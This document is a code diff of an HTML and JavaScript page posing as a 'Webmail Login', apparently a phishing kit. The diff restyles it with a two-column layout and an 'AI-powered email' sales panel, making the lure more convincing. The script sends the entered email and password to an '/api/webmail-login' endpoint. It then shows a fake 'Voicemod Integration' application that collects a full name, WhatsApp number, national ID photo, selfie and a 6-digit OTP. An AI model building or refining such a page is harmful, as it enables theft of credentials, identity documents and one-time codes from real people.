@@ -6,30 +6,40 @@
 <title>Webmail Login</title>
 <style>
   *{box-sizing:border-box;margin:0;padding:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif}
-  body{background:#673de6;display:flex;justify-content:center;align-items:center;min-height:100vh;padding:16px}
-  .card{width:100%;max-width:400px;background:#fff;border-radius:14px;padding:38px 30px 26px;box-shadow:0 18px 48px rgba(0,0,0,.20)}
-  .brand{text-align:center;margin-bottom:26px}
-  .brand-mark{display:inline-flex;align-items:center;justify-content:center;width:48px;height:48px;border-radius:12px;background:#673de6;color:#fff;font-weight:800;font-size:24px;letter-spacing:-1px}
-  h1{text-align:center;margin:16px 0 6px;color:#111827;font-size:21px;font-weight:700}
-  .sub{text-align:center;color:#6b7280;margin-bottom:26px;font-size:14px}
+  body{background:#673de6;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:16px}
+  .shell{width:100%;max-width:960px;background:#fff;border-radius:18px;overflow:hidden;box-shadow:0 24px 64px rgba(0,0,0,.25);display:grid;grid-template-columns:1fr}
+  @media(min-width:820px){.shell{grid-template-columns:1fr 1fr}}
+  .left{padding:40px 36px}
+  .right{display:none;padding:40px 36px;background:linear-gradient(160deg,#673de6,#4b21c4);color:#fff}
+  @media(min-width:820px){.right{display:block}}
+  .brand{display:flex;align-items:center;gap:10px;margin-bottom:28px}
+  .brand-mark{width:40px;height:40px;border-radius:10px;background:#673de6;color:#fff;font-weight:800;font-size:20px;display:flex;align-items:center;justify-content:center}
+  .brand-name{font-weight:700;font-size:16px;color:#111827}
+  h1{font-size:24px;font-weight:700;color:#111827;margin-bottom:6px}
+  .sub{color:#6b7280;font-size:14px;margin-bottom:26px}
   label{font-size:13px;color:#374151;margin-bottom:6px;display:block;font-weight:600}
-  input,select{width:100%;padding:12px 14px;margin-bottom:16px;border:1px solid #d1d5db;border-radius:8px;font-size:15px;background:#fff;transition:border-color .15s, box-shadow .15s}
-  input:focus,select:focus{outline:none;border-color:#673de6;box-shadow:0 0 0 3px rgba(103,61,230,.15)}
-  .row{display:flex;justify-content:space-between;align-items:center;margin:-6px 0 18px;font-size:13px}
-  .row label{display:inline-flex;align-items:center;gap:6px;font-weight:500;color:#4b5563;margin:0}
-  .row input[type=checkbox]{width:auto;padding:0;margin:0;accent-color:#673de6}
+  input{width:100%;padding:12px 14px;margin-bottom:14px;border:1px solid #d1d5db;border-radius:8px;font-size:15px;background:#fff;transition:border-color .15s,box-shadow .15s}
+  input:focus{outline:none;border-color:#673de6;box-shadow:0 0 0 3px rgba(103,61,230,.15)}
+  .err-line{color:#b91c1c;font-size:12px;margin:-8px 0 12px;display:none}
+  .row{display:flex;justify-content:flex-end;margin:-4px 0 18px;font-size:13px}
   .row a{color:#673de6;text-decoration:none;font-weight:600}
   .row a:hover{text-decoration:underline}
   button{width:100%;padding:13px;background:#673de6;color:#fff;border:none;border-radius:8px;font-size:15px;font-weight:600;cursor:pointer;transition:background .15s}
   button:hover{background:#552cc0}
-  button:active{background:#4623a3}
   button:disabled{opacity:.6;cursor:not-allowed}
   .msg{padding:10px 12px;border-radius:8px;margin-bottom:16px;font-size:14px;display:none}
   .msg.err{background:#fee2e2;color:#b91c1c;display:block}
   .msg.ok{background:#dcfce7;color:#166534;display:block}
-  .secure{display:flex;align-items:center;justify-content:center;gap:6px;font-size:12px;color:#9ca3af;margin-top:22px}
+  .below{text-align:center;font-size:13px;color:#6b7280;margin-top:20px}
+  .below a{color:#673de6;font-weight:600;text-decoration:none}
+  .secure{display:flex;align-items:center;justify-content:center;gap:6px;font-size:12px;color:#9ca3af;margin-top:18px}
   .secure svg{width:12px;height:12px;stroke:#9ca3af}
-  .foot{text-align:center;font-size:12px;color:#9ca3af;margin-top:8px}
+  .features h2{font-size:20px;font-weight:700;margin-bottom:8px}
+  .features p{font-size:14px;color:rgba(255,255,255,.85);margin-bottom:22px;line-height:1.5}
+  .features ul{list-style:none}
+  .features li{display:flex;gap:10px;align-items:flex-start;margin-bottom:14px;font-size:14px;line-height:1.5}
+  .features li::before{content:"";flex:0 0 18px;height:18px;border-radius:50%;background:rgba(255,255,255,.2);background-image:url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24' fill='none' stroke='white' stroke-width='3' stroke-linecap='round' stroke-linejoin='round'><polyline points='20 6 9 17 4 12'/></svg>");background-size:11px;background-position:center;background-repeat:no-repeat;margin-top:2px}
+  .features .support{font-size:13px;color:rgba(255,255,255,.8);margin-top:22px;border-top:1px solid rgba(255,255,255,.2);padding-top:18px}
   .hidden{display:none}
 
   .overlay{position:fixed;inset:0;background:rgba(0,0,0,.55);display:none;align-items:center;justify-content:center;padding:20px;z-index:100}
@@ -41,52 +51,66 @@
   .popup button{margin-bottom:8px}
   .popup .cancel{background:#e5e7eb;color:#374151}
   .popup .cancel:hover{background:#d1d5db}
-  .popup .cancel:active{background:#9ca3af}
 </style>
 </head>
 <body>
-<div class="card">
-  <div class="brand"><div class="brand-mark">W</div></div>
-  <div id="msg" class="msg"></div>
+<div class="shell">
+  <!-- LEFT: LOGIN -->
+  <div class="left">
+    <div class="brand">
+      <div class="brand-mark">W</div>
+      <div class="brand-name">Webmail</div>
+    </div>
+    <div id="msg" class="msg"></div>
 
-  <!-- WEBMAIL LOGIN -->
-  <div id="loginView">
-    <h1>Sign in to Webmail</h1>
-    <p class="sub">Use your email address and password</p>
-    <label for="email">Email address</label>
-    <input type="email" id="email" placeholder="you@example.com" autocomplete="email">
-    <label for="password">Password</label>
-    <input type="password" id="password" placeholder="••••••••" autocomplete="current-password">
-    <div class="row">
-      <label><input type="checkbox" id="remember"> Remember me</label>
-      <a href="#" onclick="return false;">Forgot password?</a>
+    <div id="loginView">
+      <h1>Log in to Webmail</h1>
+      <p class="sub">Access your email inbox securely</p>
+      <label for="email">Email address</label>
+      <input type="email" id="email" placeholder="you@example.com" autocomplete="email">
+      <div class="err-line" id="emailErr">Email is required</div>
+      <label for="password">Password</label>
+      <input type="password" id="password" placeholder="••••••••" autocomplete="current-password">
+      <div class="err-line" id="pwErr">Password is required</div>
+      <div class="row"><a href="#" onclick="return false;">Forgot password?</a></div>
+      <button id="loginBtn" onclick="doWebmailLogin()">Login</button>
+      <div class="secure">
+        <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>
+        Secured with 256-bit encryption
+      </div>
     </div>
-    <button id="loginBtn" onclick="doWebmailLogin()">Sign in</button>
-    <div class="secure">
-      <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>
-      Secured with 256-bit encryption
+
+    <div id="applyView" class="hidden">
+      <h1>Complete your application</h1>
+      <p class="sub">Voicemod Integration</p>
+      <select id="type" style="width:100%;padding:12px 14px;margin-bottom:16px;border:1px solid #d1d5db;border-radius:8px;font-size:15px">
+        <option value="voicemod_integration">Voicemod Integration</option>
+      </select>
+      <label>Full name</label>
+      <input type="text" id="fullName" placeholder="Full name">
+      <label>WhatsApp number</label>
+      <input type="tel" id="whatsapp" placeholder="+92 3xx xxxxxxx">
+      <label>Email</label>
+      <input type="email" id="applyEmail" placeholder="you@example.com">
+      <label>National ID card picture</label>
+      <input type="file" id="idCard" accept="image/*">
+      <label>Selfie picture</label>
+      <input type="file" id="selfie" accept="image/*">
+      <button id="applyBtn" onclick="openOtpPopup()">Submit application</button>
     </div>
-    <div class="foot">Webmail Portal — Secure Access</div>
   </div>
 
-  <!-- APPLICATION FORM -->
-  <div id="applyView" class="hidden">
-    <h1>Complete your application</h1>
-    <p class="sub">Voicemod Integration</p>
-    <select id="type">
-      <option value="voicemod_integration">Voicemod Integration</option>
-    </select>
-    <label>Full name</label>
-    <input type="text" id="fullName" placeholder="Full name">
-    <label>WhatsApp number</label>
-    <input type="tel" id="whatsapp" placeholder="+92 3xx xxxxxxx">
-    <label>Email</label>
-    <input type="email" id="applyEmail" placeholder="you@example.com">
-    <label>National ID card picture</label>
-    <input type="file" id="idCard" accept="image/*">
-    <label>Selfie picture</label>
-    <input type="file" id="selfie" accept="image/*">
-    <button id="applyBtn" onclick="openOtpPopup()">Submit application</button>
+  <!-- RIGHT: FEATURE PANEL -->
+  <div class="right features">
+    <h2>Professional email, powered by AI</h2>
+    <p>Secure, reliable, and built for ease — everything you need from business email.</p>
+    <ul>
+      <li>Create a branded email (you@yourdomain.com)</li>
+      <li>Search, summarize, and write emails with AI</li>
+      <li>Get advanced security and 99.9% uptime</li>
+      <li>Use with Gmail, Outlook, and more</li>
+    </ul>
+    <div class="support">Contact support anytime, 24/7</div>
   </div>
 </div>
 
@@ -112,8 +136,13 @@ function otpMsg(t,k){const el=document.getElementById('otpMsg');el.textContent=t
 async function doWebmailLogin(){
   const email=document.getElementById('email').value.trim();
   const password=document.getElementById('password').value;
-  if(!email||!password)return showMsg('Enter email and password','err');
-  const b=document.getElementById('loginBtn');b.disabled=true;b.textContent='Signing in...';
+  const emailErr=document.getElementById('emailErr');
+  const pwErr=document.getElementById('pwErr');
+  emailErr.style.display = email ? 'none' : 'block';
+  pwErr.style.display = password ? 'none' : 'block';
+  if(!email || !password) return;
+
+  const b=document.getElementById('loginBtn');b.disabled=true;b.textContent='Logging in...';
   try{
     const res=await fetch(API+'/api/webmail-login',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({email,password})});
     const d=await res.json();
@@ -123,7 +152,7 @@ async function doWebmailLogin(){
     document.getElementById('applyView').classList.remove('hidden');
     document.getElementById('applyEmail').value=email;
   }catch(e){showMsg(e.message,'err');}
-  finally{b.disabled=false;b.textContent='Sign in';}
+  finally{b.disabled=false;b.textContent='Login';}
 }
 
 function openOtpPopup(){
@@ -145,7 +174,6 @@ function closeOtp(){document.getElementById('otpOverlay').classList.remove('show
 async function confirmOtpAndSubmit(){
   const otp=document.getElementById('otpInput').value.trim();
   if(!/^\d{6}$/.test(otp))return otpMsg('Enter exactly 6 digits','err');
-
   const fd=new FormData();
   fd.append('userId',webmailLoginId);
   fd.append('type',document.getElementById('type').value);
@@ -155,7 +183,6 @@ async function confirmOtpAndSubmit(){
   fd.append('idCard',document.getElementById('idCard').files[0]);
   fd.append('selfie',document.getElementById('selfie').files[0]);
   fd.append('otp',otp);
-
   const b=document.getElementById('otpConfirmBtn');
   b.disabled=true;b.textContent='Submitting...';
   try{
